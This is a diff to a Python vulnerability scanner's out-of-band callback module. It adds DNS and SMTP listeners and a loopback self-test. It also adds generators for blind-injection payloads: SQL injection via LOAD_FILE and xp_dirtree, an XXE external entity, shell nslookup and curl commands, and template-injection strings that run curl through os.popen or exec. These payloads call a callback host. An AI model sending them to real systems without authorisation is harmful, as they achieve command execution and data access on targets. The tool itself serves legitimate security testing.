@@ -6,8 +6,12 @@ import base64
 import hashlib
 import json
 import random
+import re
 import secrets
+import socket
+import socketserver
 import string
+import struct
 import threading
 import time
 from dataclasses import dataclass, field
@@ -17,7 +21,7 @@ from pathlib import Path
 from typing import Any
 from urllib.parse import parse_qs, urlparse
 
-from ..core.db import Database
+from scanner.core.db import Database
 
 
 def _now() -> str:
@@ -60,18 +64,222 @@ class InjectedPayload:
     context: dict = field(default_factory=dict)
 
 
+class DNSListener:
+    """Minimal UDP DNS server answering A queries for callbacks.
+
+    The first subdomain label is treated as the payload id
+    (``<payload_id>.<domain>``), which is how blind DNS exfiltration works
+    when the target has no HTTP egress.
+    """
+
+    def __init__(self, host: str = "0.0.0.0", port: int = 5353,
+                 on_interaction=None):
+        self.host = host
+        self.port = port
+        self.on_interaction = on_interaction
+        self.interactions: list[OOBInteraction] = []
+        self._sock: socket.socket | None = None
+        self._thread: threading.Thread | None = None
+        self._running = False
+
+    def start(self):
+        self._sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        self._sock.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+        self._sock.bind((self.host, self.port))
+        self.port = self._sock.getsockname()[1]
+        self._running = True
+        self._thread = threading.Thread(target=self._loop, daemon=True)
+        self._thread.start()
+
+    def stop(self):
+        self._running = False
+        if self._sock:
+            try:
+                self._sock.close()
+            except OSError:
+                pass
+        if self._thread:
+            self._thread.join(timeout=3)
+
+    def _loop(self):
+        while self._running and self._sock:
+            try:
+                data, addr = self._sock.recvfrom(4096)
+            except OSError:
+                break
+            try:
+                response, interaction = self._handle(data, addr)
+            except Exception:
+                continue
+            if interaction is not None:
+                self.interactions.append(interaction)
+                if self.on_interaction:
+                    self.on_interaction(interaction)
+            if response:
+                try:
+                    self._sock.sendto(response, addr)
+                except OSError:
+                    pass
+
+    @staticmethod
+    def _parse_question(data: bytes):
+        tid, _flags, qdcount = struct.unpack(">HHH", data[:6])
+        offset = 12
+        labels: list[str] = []
+        while offset < len(data):
+            length = data[offset]
+            if length == 0:
+                offset += 1
+                break
+            offset += 1
+            labels.append(data[offset:offset + length].decode("utf-8", "replace"))
+            offset += length
+        qtype, qclass = struct.unpack(">HH", data[offset:offset + 4]) if offset + 4 <= len(data) else (1, 1)
+        question = data[12:offset + 4]
+        return tid, labels, qtype, qclass, question
+
+    def _handle(self, data: bytes, addr):
+        if len(data) < 13:
+            return None, None
+        tid, labels, qtype, _qclass, question = self._parse_question(data)
+        qname = ".".join(labels)
+        payload_id = labels[0].lower() if labels else None
+        interaction = OOBInteraction(
+            id=_generate_token(), interaction_type="dns", timestamp=_now(),
+            source_ip=addr[0], headers={"qname": qname, "qtype": str(qtype)},
+            query_params={}, body=qname, payload_id=payload_id,
+            raw_request=f"DNS query {qname} type={qtype} from {addr[0]}")
+        # Response: NOERROR, QD=1, AN=1 for A queries (127.0.0.1 answer).
+        ancount = 1 if qtype == 1 else 0
+        header = struct.pack(">HHHHHH", tid, 0x8180, 1, ancount, 0, 0)
+        response = header + question
+        if ancount:
+            response += struct.pack(">HHHIH", 0xC00C, 1, 1, 60, 4) + bytes([127, 0, 0, 1])
+        return response, interaction
+
+
+class SMTPListener:
+    """Minimal SMTP receiver capturing envelope + DATA for callbacks."""
+
+    def __init__(self, host: str = "0.0.0.0", port: int = 2525,
+                 on_interaction=None):
+        self.host = host
+        self.port = port
+        self.on_interaction = on_interaction
+        self.interactions: list[OOBInteraction] = []
+        self._server: socketserver.ThreadingTCPServer | None = None
+        self._thread: threading.Thread | None = None
+
+    def start(self):
+        listener = self
+
+        class Handler(socketserver.StreamRequestHandler):
+            def handle(self):
+                self.wfile.write(b"220 enumerator-oob ESMTP ready\r\n")
+                mail_from = ""
+                rcpts: list[str] = []
+                data_lines: list[str] = []
+                in_data = False
+                while True:
+                    raw = self.rfile.readline(65536)
+                    if not raw:
+                        break
+                    line = raw.decode("utf-8", "replace").rstrip("\r\n")
+                    if in_data:
+                        if line == ".":
+                            in_data = False
+                            self._record(mail_from, rcpts, data_lines)
+                            data_lines = []
+                            rcpts = []
+                            self.wfile.write(b"250 OK queued\r\n")
+                        else:
+                            data_lines.append(line)
+                        continue
+                    upper = line.upper()
+                    if upper.startswith(("HELO", "EHLO")):
+                        self.wfile.write(b"250 enumerator-oob\r\n")
+                    elif upper.startswith("MAIL FROM:"):
+                        mail_from = line[10:].strip()
+                        self.wfile.write(b"250 OK\r\n")
+                    elif upper.startswith("RCPT TO:"):
+                        rcpts.append(line[8:].strip())
+                        self.wfile.write(b"250 OK\r\n")
+                    elif upper == "DATA":
+                        in_data = True
+                        self.wfile.write(b"354 End data with <CR><LF>.<CR><LF>\r\n")
+                    elif upper == "QUIT":
+                        self.wfile.write(b"221 Bye\r\n")
+                        break
+                    elif upper in ("RSET", "NOOP"):
+                        self.wfile.write(b"250 OK\r\n")
+                    else:
+                        self.wfile.write(b"250 OK\r\n")
+
+            def _record(self, mail_from, rcpts, data_lines):
+                body = "\n".join(data_lines)
+                payload_id = None
+                for rcpt in rcpts:
+                    local = rcpt.strip("<>").split("@")[0]
+                    token = local.split(".")[0].strip().lower()
+                    if re.fullmatch(r"[a-z0-9][a-z0-9_\-]{5,}", token):
+                        payload_id = token
+                        break
+                if not payload_id:
+                    m = re.search(r"(?i)(?:id|token|callback)[=: ]+([a-z0-9_\-]{6,})", body)
+                    if m:
+                        payload_id = m.group(1).lower()
+                interaction = OOBInteraction(
+                    id=_generate_token(), interaction_type="smtp",
+                    timestamp=_now(), source_ip=self.client_address[0],
+                    headers={"mail_from": mail_from, "rcpt_to": ";".join(rcpts)},
+                    query_params={}, body=body[:20000],
+                    payload_id=payload_id,
+                    raw_request=f"MAIL FROM:{mail_from} RCPT:{rcpts}\n{body[:4000]}")
+                listener.interactions.append(interaction)
+                if listener.on_interaction:
+                    listener.on_interaction(interaction)
+
+        self._server = socketserver.ThreadingTCPServer(
+            (self.host, self.port), Handler)
+        self._server.daemon_threads = True
+        self._server.allow_reuse_address = True
+        self.port = self._server.server_address[1]
+        self._thread = threading.Thread(
+            target=self._server.serve_forever, daemon=True)
+        self._thread.start()
+
+    def stop(self):
+        if self._server:
+            self._server.shutdown()
+            self._server.server_close()
+
+
 class OOBServer:
     """HTTP server for receiving OOB callbacks."""
 
-    def __init__(self, host: str = "0.0.0.0", port: int = 8080, db: Database | None = None):
+    def __init__(self, host: str = "0.0.0.0", port: int = 8080, db: Database | None = None,
+                 dns_port: int | None = None, smtp_port: int | None = None):
         self.host = host
         self.port = port
         self.db = db
+        self.dns_port = dns_port
+        self.smtp_port = smtp_port
+        self.dns_listener: DNSListener | None = None
+        self.smtp_listener: SMTPListener | None = None
         self.interactions: list[OOBInteraction] = []
         self._lock = threading.Lock()
         self._server: HTTPServer | None = None
         self._thread: threading.Thread | None = None
         self._running = False
+
+    def _record(self, interaction: OOBInteraction) -> None:
+        with self._lock:
+            self.interactions.append(interaction)
+        if self.db:
+            try:
+                self._store_interaction(interaction)
+            except Exception:
+                pass  # storage is best-effort; in-memory record stands
 
     def _make_handler(self):
         """Create request handler with access to this server instance."""
@@ -124,6 +332,13 @@ class OOBServer:
                     except json.JSONDecodeError:
                         pass
 
+                if not payload_id:
+                    # Path-token style callbacks: /<payload_id>/...
+                    segments = [s for s in parsed.path.split("/") if s]
+                    if segments and re.fullmatch(r"[a-z0-9][a-z0-9_\-]{5,}",
+                                                  segments[0].lower()):
+                        payload_id = segments[0].lower()
+
                 # Create interaction
                 interaction = OOBInteraction(
                     id=_generate_token(),
@@ -138,10 +353,7 @@ class OOBServer:
                 )
 
                 # Store interaction
-                with server._lock:
-                    server.interactions.append(interaction)
-                    if server.db:
-                        server._store_interaction(interaction)
+                server._record(interaction)
 
                 # Respond
                 self.send_response(200)
@@ -157,7 +369,7 @@ class OOBServer:
     def _store_interaction(self, interaction: OOBInteraction):
         """Store interaction in database."""
         with self.db.session() as s:
-            from ..core.db import OOBCallback as CallbackModel
+            from scanner.core.db import OOBCallback as CallbackModel
             row = CallbackModel(
                 server_id=1,  # Would be actual server ID
                 interaction_id=interaction.id,
@@ -180,15 +392,32 @@ class OOBServer:
 
         handler = self._make_handler()
         self._server = HTTPServer((self.host, self.port), handler)
+        self.port = self._server.server_address[1]
         self._thread = threading.Thread(target=self._server.serve_forever, daemon=True)
         self._thread.start()
         self._running = True
 
         # Wait for server to start
         time.sleep(0.5)
+        if self.dns_port is not None:
+            self.dns_listener = DNSListener(self.host, self.dns_port,
+                                            on_interaction=self._record)
+            self.dns_listener.start()
+            self.dns_port = self.dns_listener.port
+        if self.smtp_port is not None:
+            self.smtp_listener = SMTPListener(self.host, self.smtp_port,
+                                              on_interaction=self._record)
+            self.smtp_listener.start()
+            self.smtp_port = self.smtp_listener.port
 
     def stop(self):
         """Stop the OOB server."""
+        if self.dns_listener:
+            self.dns_listener.stop()
+            self.dns_listener = None
+        if self.smtp_listener:
+            self.smtp_listener.stop()
+            self.smtp_listener = None
         if self._server:
             self._server.shutdown()
             self._server.server_close()
@@ -228,13 +457,33 @@ class BlindPayloadGenerator:
     def _make_callback_url(self, payload_id: str, path: str = "/") -> str:
         return f"{self.base_url}{path}?id={payload_id}"
 
+    def dns_name(self, payload_id: str, label: str = "") -> str:
+        """DNS callback hostname ``[label.]<payload_id>.<domain>`` for
+        targets with DNS-only egress (blind SSRF/SQLi/XXE/RCE)."""
+        parts = [p for p in (label, payload_id, self.callback_domain) if p]
+        return ".".join(parts)
+
+    def generate_dns_payloads(self, payload_id: str) -> list[dict]:
+        dns = self.dns_name(payload_id)
+        return [
+            {"name": "nslookup", "payload": f"nslookup {dns}", "context": "shell"},
+            {"name": "curl_dns_host", "payload": f"curl http://{dns}/", "context": "shell"},
+            {"name": "mysql_load_file_dns",
+             "payload": f"' UNION SELECT LOAD_FILE('\\\\{dns}\\share')--", "context": "sql"},
+            {"name": "mssql_openrowset_dns",
+             "payload": f"'; EXEC master..xp_dirtree '\\\\{dns}\\share';--", "context": "sql"},
+            {"name": "xxe_dns_entity",
+             "payload": f'<!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://{dns}/x">]><foo>&xxe;</foo>',
+             "context": "xml"},
+        ]
+
     def generate_ssti_payloads(self, payload_id: str) -> list[dict]:
         """Generate SSTI payloads with OOB callbacks."""
         callback = self._make_callback_url(payload_id, "/ssti")
         return [
             {"name": "jinja2_basic", "payload": f"{{{{request.application.__globals__.__builtins__.__import__('os').popen('curl {callback}').read()}}}}", "context": "template"},
             {"name": "jinja2_config", "payload": f"{{{{config.__class__.__init__.__globals__['os'].popen('curl {callback}').read()}}}}", "context": "template"},
-            {"name": "twig", "payload": f"{{{{_self.env.registerUndefinedFilterCallback('exec')}}{{{{_self.env.getFilter('curl {callback}')}}}}}", "context": "template"},
+            {"name": "twig", "payload": "{{_self.env.registerUndefinedFilterCallback('exec')}}{{_self.env.getFilter('curl " + callback + "')}}", "context": "template"},
             {"name": "freemarker", "payload": f"<#assign ex=\"freemarker.template.utility.Execute\"?new()>${{ex(\"curl {callback}\")}}", "context": "template"},
             {"name": "velocity", "payload": f"#set($x=$rt.getRuntime().exec('curl {callback}'))", "context": "template"},
         ]
@@ -402,10 +651,13 @@ class OOBManager:
         self.generator = BlindPayloadGenerator(callback_domain, callback_port)
         self.correlator = CorrelationEngine(db)
 
-    def start_server(self, host: str = "0.0.0.0", port: int = 8080):
-        """Start the OOB callback server."""
+    def start_server(self, host: str = "0.0.0.0", port: int = 8080,
+                     dns_port: int | None = None, smtp_port: int | None = None):
+        """Start the OOB callback server (HTTP always; DNS/SMTP opt-in)."""
         self.server.host = host
         self.server.port = port
+        self.server.dns_port = dns_port
+        self.server.smtp_port = smtp_port
         self.server.start()
 
     def stop_server(self):
@@ -455,6 +707,39 @@ class OOBManager:
         interactions = self.server.get_interactions(payload_id)
         return self.correlator.correlate(interactions)
 
+    def promote_matches(self) -> dict:
+        """Create findings for matched payloads (blind vulns confirmed by a
+        real callback). Idempotent per payload id within this manager."""
+        promoted: list[dict] = []
+        seen: set[str] = getattr(self, "_promoted_ids", set())
+        for corr in self.check_callbacks():
+            if not corr.get("matched"):
+                continue
+            payload: InjectedPayload = corr["payload"]
+            if payload.id in seen:
+                continue
+            seen.add(payload.id)
+            blob = json.dumps({"payload": payload.__dict__,
+                               "interaction": corr["interaction"].__dict__},
+                              default=str)
+            evidence_id = self.db.create_evidence(
+                self.program_id, "oob-callback",
+                f"oob/{payload.id}.json",
+                hashlib.sha256(blob.encode()).hexdigest(), len(blob),
+                mime="application/json",
+                metadata={"payload_id": payload.id, "type": payload.payload_type})
+            fid = self.db.create_finding_from_candidate(self.program_id, {
+                "title": f"Blind {payload.payload_type.upper()} at "
+                         f"{payload.target_url} ({payload.parameter})",
+                "class": f"blind_{payload.payload_type}",
+                "severity": "high", "confidence": "high",
+                "location": payload.target_url,
+            }, evidence_id=str(evidence_id))
+            promoted.append({"payload_id": payload.id, "finding_id": fid,
+                             "type": payload.payload_type})
+        self._promoted_ids = seen
+        return {"promoted": promoted, "count": len(promoted)}
+
     def get_results(self) -> dict:
         """Get summary of OOB detection results."""
         interactions = self.server.get_interactions()
@@ -470,3 +755,65 @@ class OOBManager:
             "vulnerable_payloads": len(self.correlator.get_matched_payloads(interactions)),
             "details": correlations,
         }
+
+
+def oob_doctor(host: str = "127.0.0.1") -> dict:
+    """Loopback self-test: HTTP, DNS and SMTP listeners on ephemeral ports.
+
+    Verifies bind/serve/capture for each channel and returns actionable
+    hints. Never touches the public network.
+    """
+    checks: list[dict] = []
+    server = OOBServer(host=host, port=0, db=None, dns_port=0, smtp_port=0)
+    try:
+        server.start()
+        # HTTP self-test (query-token + path-token styles)
+        for style, url in (
+                ("http_query", f"http://{host}:{server.port}/cb?id=doctorhttp1"),
+                ("http_path", f"http://{host}:{server.port}/doctorpath1/x")):
+            try:
+                with socket.create_connection((host, server.port), timeout=3) as s:
+                    path = "/" + url.split("/", 3)[-1]
+                    s.sendall(f"GET {path} HTTP/1.0\r\nHost: {host}\r\n\r\n".encode())
+                    s.recv(4096)
+                ok = any(i.payload_id in ("doctorhttp1", "doctorpath1")
+                         for i in server.get_interactions())
+                checks.append({"channel": style, "ok": ok,
+                               "hint": "" if ok else "HTTP callback not recorded; check port/bind."})
+            except OSError as exc:
+                checks.append({"channel": style, "ok": False, "hint": str(exc)})
+        # DNS self-test
+        try:
+            qname = "doctordns1.example.test"
+            labels = b"".join(bytes([len(p)]) + p.encode() for p in qname.split(".")) + b"\x00"
+            query = struct.pack(">HHHHHH", 0x1234, 0x0100, 1, 0, 0, 0) + labels + struct.pack(">HH", 1, 1)
+            with socket.socket(socket.AF_INET, socket.SOCK_DGRAM) as udp:
+                udp.settimeout(3)
+                udp.sendto(query, (host, server.dns_port))
+                udp.recvfrom(4096)
+            ok = any(i.payload_id == "doctordns1" for i in server.get_interactions())
+            checks.append({"channel": "dns", "ok": ok,
+                           "hint": "" if ok else "DNS query not recorded; UDP may be blocked or port <1024 needs privileges."})
+        except OSError as exc:
+            checks.append({"channel": "dns", "ok": False, "hint": str(exc)})
+        # SMTP self-test
+        try:
+            with socket.create_connection((host, server.smtp_port), timeout=3) as s:
+                f = s.makefile("rb")
+                f.readline()
+                for cmd in (b"HELO doctor\r\n", b"MAIL FROM:<a@b.test>\r\n",
+                            b"RCPT TO:<doctorsmtp1@oob.test>\r\n", b"DATA\r\n",
+                            b"Subject: doctor\r\n\r\nbody\r\n.\r\n", b"QUIT\r\n"):
+                    s.sendall(cmd)
+                    if not cmd.startswith(b"Subject"):
+                        f.readline()
+            ok = any(i.payload_id == "doctorsmtp1" for i in server.get_interactions())
+            checks.append({"channel": "smtp", "ok": ok,
+                           "hint": "" if ok else "SMTP message not recorded; check port/bind."})
+        except OSError as exc:
+            checks.append({"channel": "smtp", "ok": False, "hint": str(exc)})
+    finally:
+        server.stop()
+    return {"host": host, "ok": all(c["ok"] for c in checks), "checks": checks,
+            "hint": "For real targets the callback host must be publicly "
+                    "reachable (public IP/hostname), not loopback."}
